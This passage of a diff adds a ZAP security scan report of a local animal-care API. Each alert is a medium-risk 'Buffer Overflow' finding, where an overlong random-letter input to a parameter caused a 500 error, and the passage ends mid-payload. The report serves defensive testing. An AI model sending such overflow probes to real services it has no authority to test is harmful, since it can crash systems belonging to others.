@@ -1,0 +1,3619 @@
+{
+	"@programName": "ZAP",
+	"@version": "2.17.0",
+	"@generated": "Mon, 15 Jun 2026 03:05:52",
+	"created": "2026-06-15T03:05:52.829352744Z",
+	"site":[ 
+		{
+			"@name": "http://localhost:8080",
+			"@host": "localhost",
+			"@port": "8080",
+			"@ssl": "false",
+			"alerts": [ 
+				{
+					"pluginid": "30001",
+					"alertRef": "30001",
+					"alert": "Buffer Overflow",
+					"name": "Buffer Overflow",
+					"riskcode": "2",
+					"confidence": "2",
+					"riskdesc": "Medium (Medium)",
+					"desc": "<p>Buffer overflow errors are characterized by the overwriting of memory spaces of the background web process, which should have never been modified intentionally or unintentionally. Overwriting values of the IP (Instruction Pointer), BP (Base Pointer) and other registers causes exceptions, segmentation faults, and other process errors to occur. Usually these errors end execution of the application in an unexpected way.</p>",
+					"instances":[ 
+						{
+							"id": "17100",
+							"uri": "http://localhost:8080/api/anexos?entidade=entidade&entidadeId=10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos (entidade,entidadeId)",
+							"method": "GET",
+							"param": "entidadeId",
+							"attack": "eMGRICpgOGwjjcoDnZbKWMkSvsOFCsKdpbujJRgmkkuRxgmiXjjKZwnDQILHlubLEeDKDIxnnAVgnbCwANFkRXqCIENaTYKltAQulvkjbsyOZQXlbKGYIhdQSLtZdOdMxBeoxdnCqpFDPuaOXfhlrXQVrHOgENVYviCVubEFYJEPnYaLXWOgUeeKnmptNYSgfZLMkVPfvThfyoGYkwcNdwvrCPQZEDiOyYkUVEfCwKqHgTUWPLmlSqqKQPtGGMvlimmAMOFlUNRaRpcSNoXxwohGkdDlFqyUvugxvvmRnOuGORrJjnCsfUWXFlRLPdEnaYLSpaWyYAErxJRrcXGqbyhOpOZpKVylTKHgmKhsZXqhXraaNjWqeFOOWbPFJBiFXYjEqfCbavoVnVrEtZkTJdECwipRjiexwClVMCcEfHeqgwWxCfmoKuLYfgcapfBqrOsYVXsnGEKHiIAeJpQlLlGqONQqKmpQmsKBcRjrYMKvNoilTWAepLRZPXEcCTEixWHCctbdFcDehsxnjmssTXfgntmHOFUMGKYNUfwQFdvNPemZhwcABjbbbJRArhpnQWNyasrFKUxAUiYuKSWYXuwnVFUvLaRXmYgDiurSmZQuclbwRUevwpnNZsULGBPpZdrNUdvieMAqSmqbySSRRgyjIOwOnPeCFsBNVtTIbwgouiGrthZpcmTRWfuydoGbODVOGBFgbebunjyHKHcbZgeFIctVRGAhwAldcmmoyvLYVRkdwoEFbJEWFNcKidBsQyMYoRgMrQUMUHFGwSYaKByPlbkCRQnscHLDAOaqNoFGbEallFIZZZgrrICqetEWDehCFyjgPMiaBiiTkyCRVoKEKJRowaryyVRXWBRXxawEqRBkmCBaVRwOSUyHOXJgYZYFnOvDoBDprluiibpBTgNHLUpgXiltWUsdDHKXbxlZAZasweyZSvPmHqsgaUMPyHOnJdUDvIPFiWBVhOdDEGeDTAItrBWfmJYkpmrYfieOETvXrIsAqgxYNQxOhDqivGLVoLACkdDpLANAnVEDxxllEjUXAwVOtbYbQnhxanMyRicVVdgyVNAOCXCBGSsjKKpsGPPFtaXJKmXTILvlRfOBreRITovejcAqNuNHYmXDOYofxncSReLRiPKgkOoJeARNvxrxAHDcNJbuqURiZdBAuLWKTsHmfkmqlAldTKBTAaSuDbHEcUksPBOTYPEVLlCdkZmBedLwqaqhyFuRFhPESwguXEHpQdfSGNbSkneWDnCvyOqLUKVCmLoCVppDKUMSZyfjkAJpnAluhwOfrIgNEINKpGnGHilAfKsCqoQtarBAtqRnUTJPDdAyPAQWrqCKkEAKKEFOHEDNpHniYOyNHBIblVDeFKcYfKEDHAvnIGoXuHovPYtYUAMCHPrkeqEIIVbvOhvrqYATYNFaFvBXbpNDlfnHPWOiXdqnDCNpiSkGxXeiXbOorAFdfjQVRrlBKTjJPCDbGqsZJuFKxpHDdJCVxBGqZsNIFJasSDwAvdqWNFoZqZuQIHmaelmCRTiGAsOoIdmZcVCBhUnGyUGrGbgyDxAudxiRCqGJBVRLtcdIaAXrUXSuJUKfDhTlCXMkrDQOcIIjLVYyoSGDfyuHdxJrIjNBmnMsanKKwHEqAGNfetdfILFHSbMuWrmOwPIGNChZgvoyUedMsuPgqVlZknEtfKLraIvsQYawsMWQMRfPnuaJoQeySLrHYKuxPwUJyxCfjYBZiypGDrLKqnjQpiCHOqnLyvJDgNtaYHAKooHnISyOptUVvAXAXAKrrMfFYSXIVHDahDKDopDCIURlXJrkKxYFbxwGxreTSxohVbfHqrMNVRxQSHThaqxrUDlpomCjPYoQHuxvNEWamVySKQlfkwvpbSXWNxVvjJNEVPdywGNlmLcJFJSNEibGmnExHdRmsoxJQFlvUIAYTWZCKWdavabGtcgZRSnEfBphZKEYPFSHFRGQfMnZJPRxyMORRQpyCxJxpPhpffCKYtuTauUdsYNWnkXaFdrGhsLaSiNNkldZgQjedpmxjPyWRoeIDUfHmIPEZwiYNDcIHFxWkQPAMycEBbTBjyhSgBjZWFmmMKhc",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "17108",
+							"uri": "http://localhost:8080/api/animais/validar-fase?especie=CACHORRO&fase=FILHOTE",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/validar-fase (especie,fase)",
+							"method": "GET",
+							"param": "especie",
+							"attack": "NVGPWBStZOcOoaAAXvDQuLAwpSpRCWCBwMuUjdcciAlRGdImuBIAFUKtDcnqbvnVWehvGdvmLYVomptiqkoxLUqCBWAXwTOJGncyHbSaRcOGyZUiEQAOlDDKUNJDcyBxdCbuyuMEFRmKxxgqkqdJpbddIwYysqeAalrYowpdwvfvPFQPZkZSMVnUOFSjrhGTgggZnRkHecspIfJyNXtkvPmpGXKOTXVoJaPseBpqbppOWhOesQgJTqEaZAWHIqbefCmAqtxbaFPWIDNEGdoXJmhtbFQRXgFnaINoWTsxZgcVyavXeMJeJEVHZfvFhDRWxtYyLyOjUVuJYuCZpSQWiOleKVAoLIXvDwXLkrATIcTiVjdjidnYJJduyJVpOocKVPCCeRKHCYvuUSMafMcseHASyLCqbIKXbvSkXAjKBWBVstUDDUyhQxilWQOStOXPWauYYybZsVMOfieFWaBFuwOBdFaneWimquAgSLFQpRqOvyYdAEGZcJhXFdtnXRYjyPNuQsNpnJCODyveKxbRlSYhcJHGiUVZJULBpTsdOUVPFYtdqTwjFvDsyNtFmWIUFoRQmCWjeGXUtTVDhhCaLJSNftSgCOaYZxeOLxQBWbuZwQayvrbCVbMWFTnUUSBlcPcZldkNbKQZoXYjuQRMxTIWZcZmEWSNxSerGycuXLljJjBdBiUhSlPwfuZAvKmEGamLFNkBJYaOQZFsmuOhMYnNGuFauiQeOuHMdSeypYxAdbBWXSJbeqRKdEwmurVlfavnXmHmrLJuwAFEGcPIRdYcgYVlckhukVkrMKMAaddpvtZVxiZXgbPfWQjHmvPrXMXaqrNURDMMmoBbFtEYUFoeIIyTiZixwwNrUxakHagEEevwkLQKXRnaufTDCjblHATYUJdfCRgeKOkWUfFMPhtdUsuGBkoottHWRcsUHcdHuENJMoNUBQMbVeXHHRZNRLGKkJqhuQsKIsVgacLjhTqxCwtfTHLHHfTZovPTcuZcuBPxnWjsjLshQOAxofGJPskRcOSeoZQhiMJOYptjgWIgJpDRWLKgnSAAobUOrkdXkXhTChoxqrmUpJlDEjTXTtvRNlavYdKuFxPswZuHcfcUtGtwmqeKABfxsQYFAvXXvgdYAjdjCoQqnjdrivnXIqIujygxAedfXbjUsarBmvMhntMXFTUXRHPnJTJsptLnjyqFXXMacnMlUQalXuWfGZfniGiXcEpLcJGIiYuyAsaBxkMHUDKQbbAFdvkqbMHOJybvvRuCTHHqEGqWXMOCCosdcKNVDDycdhtiVflBGPLXLVLLXQRPcuNBAZVVZRsIhHOXAPqGEnEHxOxPpiuwjOcRkokptnEtIAecingeoMnSVUdpaVRLqZWjxMyNAtrLyCXtAkcfsfsKfWFFBERydiKOJrcejtuKirJeMlfCREUaNLMYZmWSMVXpWVdHjxKCiKhxMlTUrSYJYLQNlXEuKSrsubcKOhyuXpoDSrjQXEwndlGqThfkTBSyBBMQRJDNtBBIVokBoHvPlZxdtPlsbsZPYaWGlBXpWRMKoyscMfoqnIfbQTKAPtnKPrhWCdXMeVweePqQqBryWqTcPhMUXRVJhKqHcrGAtdgrRTMXmFrvktqSTsgBFfYURaEAImyoHOxSVGhkDBspRZXWiAJcsIXxmLNKlMbahrHigumTYcsTDJewiYoQpaGNaTjOIZxalpDgSIpaoIpFKClRZsaYVNanwtQFXkFUkEFNqCeCWsQndBMRVMeEEnQvuaahOPhQMgVdHVgOBnZHpfhXJVNmGrGlNloSjvkcoQUyeORwUbtARxwNoIbsvJtpBeAgWUqflRlsHuTdAeZDDBadftUTeIquQqDKtijrAwKGvlsWTTXjPnWEfskYDyWgIigVvcewaNXTeljHZjNeIUZahxEplwVcJbxDZGmZfOTBbVCDKWVQwQuELIHSAEfudJoNMNpFKaqxdOWWGsvMbWhtmerGDQrsVPLDGjSllGDfKJLfCdwvtldoWVFouIiJoLOowSZbxysToaLeijiELLMvrQVOvXkhBCCIaxalnkyJSPhMCRrcrlHMBDTMaGltQGhMLvXvnwBEFcee",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "17111",
+							"uri": "http://localhost:8080/api/animais/validar-fase?especie=CACHORRO&fase=FILHOTE",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/validar-fase (especie,fase)",
+							"method": "GET",
+							"param": "fase",
+							"attack": "GPVgLQZafjpiXCRTPpfrOuLDnPhqDWngaUJMXLCJHZXGgmprRpKQIHdAEVfKXfMYWWZnQNeUgAwuHEyrOKvpqRtDBsURfDmxiBasntxGTjVtqZmuHhgJFegVWfTkKQMTJxZKqkhbSPLcoVlPYsgIYpGpkDnlWqiyVdLAeWhAXtqEfAUMTbUDMJpwfNrvdthZoVAjhFGFrdeAxDMPynnkaTYjgIjkrLaKALBGFckVQDdaKCIFptwATRTDiZBMWLyocZPxnaghXarxYWRfZHLRAcPdAPyMcJAHfVxEOonrTPEWXaEfXkMFGDBTINbPkhiMFrNejcCsYTKfPUWDJNDqonQgvbaJsSatsialNPxeJfZxrBRPxkFDXcMkvqeGSZUYXNXMHVKsgqnXStxDpjlTvdgBMumERCAUpVoLcYkULJgHAhMATdDuBxYBNZZbkyBWdXnCGgPtbQUCLnaaPnaurMijNEouLPKZrcLpbFjkKaILDOSjCuaCvQLIjpwonYlfwqDvYZEdngxmdgIZOnoMYlZwhHEOUiZyltECCfVtjofYhHidvhDSoRlStJwqSFDSfDUioYexlbMMTCHmANctLsvMdNxMovKYBvABrDaxaQDWxnIwxECDUuNYVRpwDadQfskCJBYQXepwiVosBdjjpmCHOcHHlOEhpiodFvdFhyRHQOAmKaUivHaRLJDYWQcwGJTkmobJhudCIFHgrMKuXOWfUiQYZvBskXcQGIwvWZRESCybybEGlEydHWUtKgyTLnKSMFdWmQVlqwKeVDRpmpJsCDtMAgVXRrxlMQxrMgYSXumBhXLVBcPPIZhKHOKIpRJoBLjYxmhfNbokXrgtqllkfEHGGFcTtAZhPUrayPgFCOZDUSmNwgJVTeIldTOoDZCgemCCcxFrqQBcOywspxxiVIwYVoSLlaATqsEVHYyPseeqmyueFHWFyJKwoMCroSSuOaIobXTxoHsaQEWCLQocYUGyAAahlaeWZvCDlZLMJAgKddZXynSHBmOKRuKayxAPVQXjcoZcZhmdNktRCyhqHAwcynpubcsYmxbIPXKfXwXsaPEyYvQFkmXSQHXjlCySDDrmNYsUnUeabcJHjjUPNKjasncyowSnQGAvvbEftmLUaLoTjNsUATJfnXjaXVGSTQHrELWmiCPNGyEpLDNZbfbxaeUFtLgMjLGNxpQnlIoEuRPnyWrKUTpMidJYevSFviRwqdFgkPwgPYNjvseRcpfcoHXeycAVpZkVRumYwspZkLwwWlMUnQpmqIfklByMWcklTBeEisYsgOnIWoHtsVxbbRAcMmgtpFYRaeXPLnoSelAcJdVDlZRDnPgvLFnYkTqOpGRjoLZFqelsEIlxJBTttnioWJIqTGtNfgDgjSwQpWllcqShIfmKToYVvMoXRjVFZAiKlsTmuFkFvGtkxxrAsoLitIZLbfcExkbAyWsehyMqkjEATHXwDwkNewqxjHBNEaTeWZxwggGcImKpNFORRSfxWfDCcYHlmHVPoSIgpyZoeVtYOvopYTwwvkgZiAJlINnfErwwIeoGwmJQfWgFQmcCNDkWjGdwdbcsRxjAnPgnInegGZEtdyAxmJjyhrkwVEhyVJLTDOUBaOReoSEVhfVUNqXtnkJgBjmfEBNSlwJlHAbOpZFpsEPOJNSrojAZBWoerfWgBREstkdsCJBaBRedSNjvTEllURWBnyiRfxbAIHNQVdRUZjULpopGgJCEfqGdURCvKUEZtRTXGvCytMCBhctnEKJZNrrZPNtoJOMDfolCcoGkxPFOLDfpEfKOBnskxpCqFQZfCAOMkBKjkmcYaHwpyAKtfkdgqEKFwvUioNPrfKOGZJRCBgFghoMILLGVsvMAIVSvOkwDlVDAvJhYySQHWtWPAojJuSIWerSVsZCZaEJVFPYhSWGCUZhEeCGpuUFiGFLVvTRANgKgdKHuMLoqylfKeBZqqCCVJIpkrLTgilEKAfZIyDrbOZmZMfbYmRSKFoAokqSYTjEIQHsNVRORbdHsHhHKTXvCfOlLIaOldrqeWYIGfNEkmOiDUqbSckTJueGyUWkeRDAKRBlxJVFsLjqxdjhwFYhrpGtq",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "16991",
+							"uri": "http://localhost:8080/api/consultas",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "arquivo",
+							"attack": "atyABWRTGmYmFKUaHjrdVwPSvKHQXepJdTvEcIPofldrdjvdZYvHNtOqZOokOFaIlHXJceUdVOMUIdeldXmaZvuCvWjDyipiJGIArWyoRoNJhoTAPEXTfhDoUkxvTItYgsdOPknKsTnwWisbiXBKoVkFYPfZHkAsXFngmFULyEjqZcJJfOQmwAEbPbngUuKbEqeyhLVAuAjPgUfYySCxbFkeALbOFvYdmHuCTuOSuGlqyONyrDAJvEOsdvIdMTGTjUUlsjbyTyqnwMguhamWYJJohrRNijouelNILdJmmitFYfNhFMQdphkZMujITWewKUotrJgOnfGfpjSeJitIfoLcdcSDWEgrsKYycjmWGvJOFLERuuCokZRJQhhwmckpARFqKbkjtHyouKbPwLnqDHhaanhKHiZkWIHWWkcbaXSVRpaIniCyOgToaGPHQxbgvOApSSbHWwqiLdUeUgcIWMMApEjWrdBWyYffJdIFIsxDhgvYAxuXeiBqsNyTBfrDpPWkJHhOeSHfKvxZnubvEhNZbUtjUmPwNYcXngmqIjNnxXcXykNkdecQwncKmWRhakSAxvEAUGCucKPyhIRQJCITNApdJnnKTeOMKrAPDmWhiBtBbfgaORnOvERfqDgXwEOqTggvbQkgCOAZbkydGEOOFkEgguqTnarqFlcsieEbaNSYLrSneurPalXYpquplFKQFVqUAHKGedbSiakKBIxnhaRMMONnyjHjQEtbZMLxsZaegkKIOTqDlqIUTPbeFGlXPfPuTLJPviVajqyLXbFcwfbZQIRcKZXjSyBrUJKEvnPPfPZYmyFiriuZQbcYeEZWWdiqTvWqFaKfAJoQwkPQTZkmbkcMCNqXFAOcVjacFOTbbiBhMjqERCGYcBpmHhgIsaomWKtUqmgcISOsxaRohAqYCvUfitxmvHBbmcGdiaRVFnQawTywuPHaZftlglKLvoQFdmifecfWREmjhoESnfNpxkPseOasUoYAlgEqHMhdRJdcUTkFOofToXUjtbKKhTrRwWlnioGafOSJOeRKMcSowGwWQwWRxmxbNMJQUBNZlakyTtFRWtBGoaVdPkvyBPkxEFJyBBuaoiyTDRxESqJgOIMijqPROFMntlAAIIqnjAWFfWSESYGlbuOHoQgTjxcXLxeFfgySEDODcntgDiiXjQdqJLfEqLTpkbSuIhAqCUPHjkcgSeZiqNBRsgqnEHPLtMrPwXMFFResVtZbOoSqVQtyxKMCXLLEIgCyjxFZvdIilfGEQwZQRHtAAVYRrryBWZXcNwAeVStRbScpndIwGabaVCGoVyDRSSWkebNbQAmhDWVMCOAHVoLxDaatZVxcntWruwireGCYDytKGQcuvSVODbqeNMmcvKqeyhKlgCWcRBqsCenTapkYClulJwHBpGQjDKgZFSGKELvjtRVQkkDjrIKJfcfpjpTjXJqjOTxsJntYRrXyQruQBhGrrIuHcTFAwJecEAQTyipqvtKjfVYlZPatUOSRMTvHgYtIfSHGRybKfMmxkcynOWXuERPQLGvlEZiKicpwEHPxLHoUycGtyuCnncuofXHBlBTnNLnrciiBxPGBUNRAQeYfBcpXfCXQSKyaUCUjHaysApgnvgWtyMXXfICVDuTOCvtqVqTsfTFnacjqyAHmwrQAbpgJujDPBVxdgKVldhxNKETrhdMwIbVhoqKidqyPOrlnGxeJAvPYuOpEJoIXeOxjPYtbUYKQfYkYXJgDRlDfuAagVTXeDgddEdpRZaUEnMtiVxpZRbohfaOgVeNJcwYSNSVEwZtFiKVPSeFudalCRnChphgIhDgQibabUsCAiUsXUreWWqKFdjSgZrugUPJlAKBKELgjvMogsWeeicLeePJYZAeloEhqkkOVpWUUDLMvRIaYjkDcgbmUDlKyfRsLNvQDlfkcObpshffTulwvRCmefJBtHnugXPeVjbgBRPBLsmfMIRtTiLQaNsRpUybBLmxkcTQFEBThbrlnopbrwDhvfprUBtJqbcmuUvfLxrvnPWQJsWequOmjHWuiXfGhxcGchUhbAeXprtBPxtJnwLpGjnqtqaJZaSFKdCqDgmfKWYbL",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "16987",
+							"uri": "http://localhost:8080/api/consultas",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "arquivo",
+							"attack": "iRmYIASdIHvxUgZxcAHSJuRFmvKKhKaOFkONVnZppNpgCJXyYsndAAEspqEVSavIpbibGxYyjOjMqqLHgcWfIyiZwTCYdYJcuFbkeAZTXrGorxTjvfixuunMsPeaOcPZokYCIVlRtwTCwhxFDsSgtobpSdcpOJhBgNehADlYKIbxUilBrBJfZBlZWcaXVwgJXIARTdDcYQFQgvhLfysFYCXjMSFGMNAiOhkXdMFkAkaniGySMpoDoNKcjyXyhEwbrvJvuXemrKPBeOiXJYfXhmUaUxvAWiXcYIKdZQQjuLgcaBSlXffZaOaZhRUbaTANOQcbEtMTohknWfLUenShOdJQBHosdmsAoYeycNBsAFxCXNCxTXHKoTOuQZLTDoyJdVFWJhPhLXQjLPSvLYJbLtgDjmYePtgTnUhYxroiLhHXXMdmmJorgaiBNpPkGOKnDPRLKKRkDrcyrSJqcMOCeuqVLWvSElZLQfidynjnhRYCRCyAuuSgcorfQrdCiEmbAgIAofwNvniHnCOoXTcclesguPcMBGWJWYIHoKWdSKJLlHAYwtvIPbaDIhVKNlZbTialsmmgyOmkWSIiElMOYBXEZNUrLCeAZrWTsbRJDuWxlULVJiUQeLATwiavttbfrisGsWQSWXCdMuNXwDqsCJLFKGOMcaXarpRZbeohYwPrjitjqLowJArRppcyhwNyaKymoehXWuJyBCJsMCGEoshnjGDnuWSLHGvsdyOkBRZtUnosUEohFTsePOJBvlLIEelKiCkGFabPtAbdKxXVikWRxmUeLftWTTjHouGDTvLaxhifQbMYFYWKJcQOgRpJYhDiscPeZCRCvtGoCcPlyQFKsgHOGUuExmcBBkDCljHxKWCdUxVSmwvYpPsdDsSMiuvSkElScPOFCoibhJampaGqXZhsDDQAlqxsXSnbsofeaBKUUnweKkHFuSFlNrffuwZJmCfPbCLmSsoNDTlwfTIdULkjbajRnjSkbUiZnxvbMgqUIPEXBTeWrKQOstKfnqNZBQkEiioKDUbsEHNBZACgBhvcyyLpEkCitEExqijoMUBlMbBSAkhPXUOwoNNluFXEDWPuqpVwIfCLreXEgAHCWlkZdMtBUjULyPSNolitsmRmWIQvVxUqhgCUUudwoFBjULIkRUXXihxsmJwJmTnbaNrLTRXwcFNtcaNKuCcTTrGASQgtIYNahKnkrvZVukwQelOgBlXuOdBMPdnTuDETIefEcTUlrhYsEZyWmkOvgnMQgbjaISPFGyeGxuwBpFOqqNHTkTAsxrMAWMBrjKlHDqsqbjVQXYEdaUHFwlffGpLmMnDvjbmNRWISayeSEqRovOTdAPhKKUyYGSKWCLUFyfaXffQbCvUgIdUXlYOeiWgnssXtrZPMIkErNBbXCqnhFTEXilhNNnfhalqvmpsukhIkxcKRMsygaqWxcxLqskRcCHkJHaSrOvoFumQapsHdcDueWGNsJuJEGiHXZNMqeNnmxIPCkQcaxFnhtLJsbterJxRPmokGBeGLgyeRdsLJAbUVwdsHfgXjUTViEMAguGKmqQxthCiWuoOTRLKiGqhasuQakZfJxulvfyecclIeHFmeTOZPQeLEPRqiKoVQREWNdMNiBMaQxOUFXfFOFcdBLOFCDtZGbkvZpgobxdiVbmiBZyaRDVYffiqGLGhjanjiXJxuVQKGVreZHZuvZrKJbHdvpjNZhuBMPQnDlaccVegwPtseSajCjciHIgefqOxwHfVbOoTqCXpiPWAEHjqMmHSkvsQfWcgJqHGpuvPUJvooFirFycBaoVKMhacjLCvvmFqplnthDsmMvRGqiLrJscFeiYJOfOopwwmvZnMCuhLctNoyPmYlDcmMEMXGTokojjGENctqXWZuKDXlZWgjhhEFuXbKkqGsQOsZQNvsVDkkYAIprRqjAKPelKhbupdyFMdiHvwbKOfsLwclAOtoNpyTpGhTWkjwIiXyUcWvgPMWAQlRHTNDVJiDAxtCRFsAgVlxrSEcCIqnEFgxBFUJPXehnyWNaFfKGMZhypIhDQHmHxEHulITCHAHTMNGbQZbiKuqpBbpvHedCfTFrdidsHNn",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "16985",
+							"uri": "http://localhost:8080/api/consultas",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "arquivo",
+							"attack": "yMJtIINBIgGpSWHVAJAGthPprfFxwZDqRdcpHgMJXXRwwhWgQPwnWjhBXaRTZWXEvrUHIZDWqHmmfcUYRXyIgtilGXtVUQDHoNOeHYiPKCQgRXUoLGKnWHIpUnKBTSPmpNCiyIwbdorslexQvclJOreUqNIYcVdYXjQVHnJsMAfYeAsNHVPhOyLXEkdWlWwYhSDXVVMLiDfMLduRdJqYsfZZESNoiusTyVyDeGPDWiWXcewkHmiuHZYqGDJyGKZOudGVsAcIfubeMuXQKudAPKBXOeLwDXjIFxgpFeoiwyKqciYKYcgEZJYmwwBLYXODVkZApNFxVwcaXTGNXMXsotVkcfNjWSppWdQVgdsJbcoNEjECXvcbuLXjVVgasPStWBpqmbpqmWQDWXNxuJXylmBZSMZkVxxUoZhPXNmpKujeLYSaPNkABApJaLSxIcVuyoyfrIMRgDPEebvgionIblxGmtcGkkkSOoJWerGIyPVSbwshwnHvmqNFFrDIdFaZIbXPuJebapfZbhYXLLaqtEKddlmERDLbbfZoSMtYDwjQQjRoISNyitrUHFhyhMZiWcOuEmwffUxgagIxvbANseQLCgiQIbidJQxRsJpwlfeThDtReRZyUWKPHxyCBDlmTROkRRbxhffHWOvIJshXXrEWtbFVersrwUcJopSVRLaKJoDeqDdcILMRvwDnSVhsTVMNKAgxdkENVBdMqjKtDssoFIPqpvMCDguEvCIhiJnxUIqGkYYbsSFURWYdDRPdwXDuBrPnvZMfqoGmRUkADHFUHgKqfOOAlwblLnJwsNiNOIJTgpNNXqxONxmOXSnlXeTInrEZMnDGlJyPFHyjdcksloppWjKijoGEsXFskCTbpILqpGYEwSOxyQGJYeoiUYmxdYKtKvGxGRwFGLLlQBuMpSCDVhyTprmfIWwMvUjssqIvoEyMkqoXiAZdSWUMLpMKeionfiIEvPKpWElnkWqsdaYikxMtDmdptSccOMVNANUQHLLbTjbTPMkcTralUULAInPMOnvoXiorEvsxLXiZPEmalDuOgCBYjxuqpFmWNAsiecsXyXFuyqPqWHmojOHcKRRLTmaUYVfbTneFuPbySifGpfjDRJvTupQqxsTVfaKXSUsBqmYmJKSoHYflykPSmbXwnnsHXeZKxYheWCmBgMDSyDfAAOiJGQbdjqyaeMBRUcmEYGaIEioNxgKDNHkUStFHTpBsLlTWtgZryqPtQUgWoQpIPTVRQBeQTBGfshuoWqFAAWXUujolbJrILKuYgarEuVZnJZAuBGctQSXsUVSqKnuvyVcOvnfgUfDctglKFqEESYYtCxfLSTbFlcuMIELNSuJYkOvYirCMDEnEXwspbfTFoSEEIALpngRQXNeGLaSXJbUXnRQSUdufifAKxQtmPOjNMCBNAOFPbJNryAtxvJtHKmkIPvApleHNieDBwrMNjsNeWpZTNQFxsnBHcrEoDYFylPasiNXwGhIUoerDTlijmYKnWcXZvAlZRIIYGaDmSOtDGPaODbXSTcXJqkqsauFFClepwYrORQjTlLpdBuVgAHWgZeFepJLoTBsDuJTjsemnGCawcMKrtNkVraLUuuAmPoBTjpQvGASPSmkThCeupDlBwnXlaidqvqTGNeCVPOxsQhVoOPdcJQaSwhcKlDhaSPMGDjtObCrflwxkpbsFTRnEBaINolukxCpHoxvwkIltYxZJgxeYAkZkrVQmfZdtuiWRWtjmIMZIBwLbUhrwmjgAPXnFEuJvguLIfiRgeIYdEPQbLAeFwIxDOaWgSVTrpAvcbKEkrTtdKWjpCkFDFTdcItxJgqSxXcvYRuWNGUmhQitfgdveGiQWgLCpHWIVhiseubDpuhiyLbkckZBPxjLmUZnMXAVaZNODiUbXCUiYjxrZidWTVjLiDObUlMbahLKpZTiRnxfIcsRJhEprocaBrwsYFjaBxDFMKuNJqjmWjwmvqeWHxEwDXWsOLSTmQvqwAXpoKWdapOitMibuTlHxacRyuEwoINTWsmrJrxYPJwpiRWHCFmtYhNxXaJWOmCWBkxlkqUsWOXDkYtHPhPSsLETBqWCKXqfOZDbY",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "17073",
+							"uri": "http://localhost:8080/api/procedimentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "arquivo",
+							"attack": "CPyfLRqTUlJiwDGfVtwxAKyUxtbPSqJqyImvADCkhMYDTZhEenseryBgoUwTdmuOqtGJpXDTpJLafYivrGnecGokMhIKLyitfVXWkZcCRNbkEilMlvOKuYrNyhBTiuKJHWTXOyFpItKeFXcWPUUDgXoqNgGkwXaDcLcfYDQsSWYaBBJoobcgGRjeFbFGgrPLFUPdysDdbUdPbcvrMYjRUjFnXNvVciOXjrWfRdmnNxAxOEXGLNkgearSSTChGgyiNxMHbZjVRbjWUKiJrEBeUwgDZPDvloWdbYUEvWsLmdXfFHpZKECkOZWiDaZfKmldEjFRiaXKmhPpixEmlyGkTxsLExgZPZDljvWALdBBQErkilqbdbRxxVyfNmBSjSxMqyEORqUBxDlVkAYYQYEhfrJwnGIUbVIvxZYqXJlRWFcRcdgJdZAgGUVdqbhyNCbJZFPkoSNeYUBrbyyuFYsEHjXwqlqhVJwmPRoXcBivTewUtBfLUGmhNVHXbwhhpoHtmcxeqOHfBoVaXAUouhfVxcwfYwdCECpSJktHTiPmGZENASgjpuFMKAJcxoQhxvhjcbeImoQjXefINAwTjMiqsWMaqgLoOMJZYEWQvfNRAkMxsebFGtSdVRZRjDqJYPBybthEijehETDGlfgtmYIjekCtgJgcclcbXSLxJLdjjPsWNyJEuvACVSGTcWQbyiIkDrsSVAbOptyRyXaknVbwLZEvypCFjGdRlgNaHquSuABDVZBuolUZUyHnKvcIvejJULwFSOEMDgDWgBOtVRuEMPZkRTNdFlnWkhJnGPdATjZvVoVXPUnVlVDLHjkKYnenxhIhokVIXeLrHkVqLSaYfYEXQmHDbEHZypcvBMcLxkhgkWPEOOyLghXbeGqYPXcvolFMLqkdLVIFLhlZdvrgUnODeGgABfDHIEeJnBKfUMUDCpiiDXKyphtTDvqrGNWOZryFHDeTeYVNndjfNMKNQoyoPARwmLrMKJyAUhGVaYChYDSFNUjviaYvXeVoWCiNgyiUwsXopaXbFSIDUdJLjOsVZGbZvxPcDcIRDqVfjVhKCBiaVnywhkLYAYfBafYMFHiDPLncNhEcPHoUYQauMfdDjNdFjvFPFHywSVBKfIeHoJJtocFuAqhjKGxZMupnCuwDkdVFOQLxFGlhrhRFEnicwKsTLZWilAwnagAUZKVlrUnNTgxNSVTyTGbLRuXCMcsBSwFsVNyoTRfkNkuqvjLSHZNVamVBjOOPCbpTvxhksloVVCusTYjctdwcXmeiNQNsOSrWlfxWobpPTsBwQcQIWuMNKjBJCPxIyyqlGyeskWJZTMRhjrbMjlJYYTDFfLIDnLdqftKMrLbBvMVUjmClPUFAFABZrGqypjcxpJNTyVYROMecqevrmFCQSbsuPPyVyAFAMSHoygdDIMkfDrqUFHGMEHiXxifxOZviSoboisLQgEuBexYXRmJRerOFdYpIXUgUswgrjfuYtBXWLZpZUtjkZrBxNCTgerBpKEgAcBtlwtvoBepiwfUGkNpFZynWITKWEdEBTwRLCcninnSCPwqwfsxpHJStVGDhGxEnHmxWiNoAEUotZjkrhmsxgmgtVBkqKynDKQqeaRVPaYIOkKSQNeSiYopdYQNIIDcZgHADDMGXcRQKexrdBEAMRtJgUjAwmxOolvmMIggTZmOURVlTseTMhAmILUXacOsOEOKaEscIKtyTOHZrUjJkGqjWBPDuCluFFACPNHuxsoKgfvBOltwYSRxNTSjUMPfXrtaAuXm